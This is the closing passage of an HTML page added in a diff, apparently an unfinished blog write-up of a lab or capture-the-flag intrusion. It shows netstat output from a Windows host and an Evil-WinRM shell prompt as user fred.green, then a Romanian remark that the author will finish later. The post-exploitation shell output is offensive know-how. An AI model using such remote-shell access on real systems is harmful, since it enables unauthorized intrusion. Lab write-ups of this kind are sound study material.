+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">47001</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49664</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">696</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49665</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">600</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49666</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">1144</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49667</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">1608</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49668</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">2124</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49669</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">2372</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49689</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">3920</span>
+</span></span><span style="display:flex;"><span>  TCP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">49699</span>             [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">0</span>                 LISTENING       <span style="color:#ae81ff">672</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">123</span>            *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">2756</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1434</span>           *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">2872</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">3389</span>           *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">460</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5353</span>           *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5355</span>           *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">51285</span>          *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">0.0</span>.0.<span style="color:#ae81ff">0</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">58344</span>          *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">137</span>         *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">10.1</span>.51.<span style="color:#ae81ff">98</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">138</span>         *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">4</span>
+</span></span><span style="display:flex;"><span>  UDP    <span style="color:#ae81ff">127.0</span>.0.<span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">61059</span>        <span style="color:#ae81ff">127.0</span>.0.<span style="color:#ae81ff">1</span><span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">61059</span>                        <span style="color:#ae81ff">2500</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">123</span>               *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">2756</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">1434</span>              *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">2872</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">3389</span>              *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">460</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5353</span>              *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">5355</span>              *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">51285</span>             *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>  UDP    [::]<span style="color:#960050;background-color:#1e0010">:</span><span style="color:#ae81ff">58344</span>             *<span style="color:#960050;background-color:#1e0010">:</span>*                                    <span style="color:#ae81ff">1524</span>
+</span></span><span style="display:flex;"><span>*Evil-WinRM* PS C:\Users\fred.green\Documents&gt;
+</span></span></code></pre></div><p>termin asta alta data ma simt imcapabil</p>
+
+            </div>
+        </article></main>
+</div>
+
+    </div>
+    <footer class="footer">
+    <span class="footer_item"> </span>
+    &nbsp;
+
+    <div class="footer_social-icons">
+</div>
+    <small class="footer_copyright">
+        © 2026 .
+        
+    </small>
+</footer>
+</body>
+
+</html>
